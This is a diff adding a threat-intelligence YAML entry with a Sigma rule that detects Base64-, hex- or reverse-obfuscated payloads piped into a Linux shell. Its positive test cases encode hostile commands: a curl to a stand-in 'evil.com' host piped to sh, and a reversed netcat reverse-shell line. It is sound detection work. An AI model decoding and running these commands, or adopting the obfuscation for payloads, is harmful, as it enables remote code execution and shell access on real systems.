@@ -1,0 +1,109 @@
+id: linux_base64_hex_pipe_to_shell
+name: Linux Base64, Hex or Reversed Payload Piped Directly to Shell
+category: cmd_obfuscation
+stage: defense_evasion
+summary: High-confidence Linux command obfuscation piping Base64-decoded (base64 -d, openssl base64 -d), Hex-decoded (xxd -r, printf \x, echo -e \x), or string-reversed (rev) payloads directly into sh/bash/zsh/eval for execution.
+homepage: https://attack.mitre.org/techniques/T1027/010/
+platform: linux
+severity: high
+confidence: official
+dc_action: alert
+office_action: hunting
+no_ioc_reason: Uses standard Linux coreutils (base64, xxd, rev, printf, openssl) chained with shell pipes to hide malicious payloads from static command signatures; detected via multi-condition Sigma rule.
+tags:
+- obfuscation
+- base64
+- defense-evasion
+- linux
+- behavioral-sigma
+first_seen: '2026-12-17'
+last_verified: '2026-12-17'
+indicators: {}
+sigma_rules:
+- filename: proc_creation_lnx_base64_hex_pipe_to_shell.yml
+  bucket: linux/process_creation
+  direction: host
+  dc_action: alert
+  office_action: hunting
+  linked_entities: []
+  title: Linux Base64, Hex or Reversed String Decoded and Piped to Shell
+  id: 2a8c7f14-9e63-4d25-b8a1-4c9e3f7b2d61
+  status: test
+  description: >-
+    Detects Linux command-line obfuscation where Base64-decoded (base64 -d / --decode,
+    openssl base64 -d), Hex-decoded (xxd -r, printf '\x...', echo -e '\x...'), or
+    character-reversed (| rev |) data is piped directly into a command interpreter
+    (sh, bash, dash, zsh) or evaluated via eval.
+  references:
+  - https://attack.mitre.org/techniques/T1027/010/
+  - https://attack.mitre.org/techniques/T1140/
+  author: Delta Threat Intelligence
+  date: '2026-12-17'
+  modified: '2026-12-17'
+  tags:
+  - attack.defense_evasion
+  - attack.execution
+  - attack.t1027.010
+  - attack.t1140
+  - attack.t1059.004
+  logsource:
+    category: process_creation
+    product: linux
+  detection:
+    selection_decode_b64:
+      CommandLine|contains:
+      - 'base64 -d'
+      - 'base64 --decode'
+      - 'base64 -D'
+      - 'base64 -di'
+      - 'openssl base64 -d'
+      - 'openssl enc -base64 -d'
+    selection_decode_hex:
+      CommandLine|contains:
+      - 'xxd -r'
+      - 'xxd -p -r'
+      - "printf '\\x"
+      - 'printf "\x'
+      - "echo -e '\\x"
+      - 'echo -e "\x'
+    selection_shell_exec:
+      CommandLine|contains:
+      - '| sh'
+      - '| bash'
+      - '| /bin/sh'
+      - '| /bin/bash'
+      - '| dash'
+      - '| zsh'
+      - '|sh'
+      - '|bash'
+      - '| eval'
+      - 'eval '
+    selection_rev_to_shell:
+      CommandLine|contains:
+      - '| rev | sh'
+      - '| rev | bash'
+      - '| rev | /bin/sh'
+      - '| rev | /bin/bash'
+      - '|rev|sh'
+      - '|rev|bash'
+    condition: ((selection_decode_b64 or selection_decode_hex) and selection_shell_exec) or selection_rev_to_shell
+  falsepositives:
+  - Rare cloud-init or bootstrap deployment scripts that inline Base64-encoded shell scripts directly into bash; baseline approved provisioning parents.
+  level: high
+  tests:
+    positive:
+    - Image: /bin/bash
+      CommandLine: 'bash -c "echo Y3VybCBodHRwOi8vZXZpbC5jb20vcC5zaCB8IHNo | base64 -d | bash"'
+    - Image: /bin/sh
+      CommandLine: 'sh -c "eval \"$(echo aWQ7d2hvYW1p | base64 --decode)\""'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "echo 69643b77686f616d69 | xxd -r -p | sh"'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "echo ''hs/nib/ e- 4444 1.1.1.1 cn'' | rev | sh"'
+    negative:
+    - Image: /bin/bash
+      CommandLine: 'bash -c "echo aGVsbG8gd29ybGQ= | base64 -d > /tmp/msg.txt"'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "openssl base64 -d -in cert.b64 -out cert.der"'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "echo 48656c6c6f | xxd -r -p"'
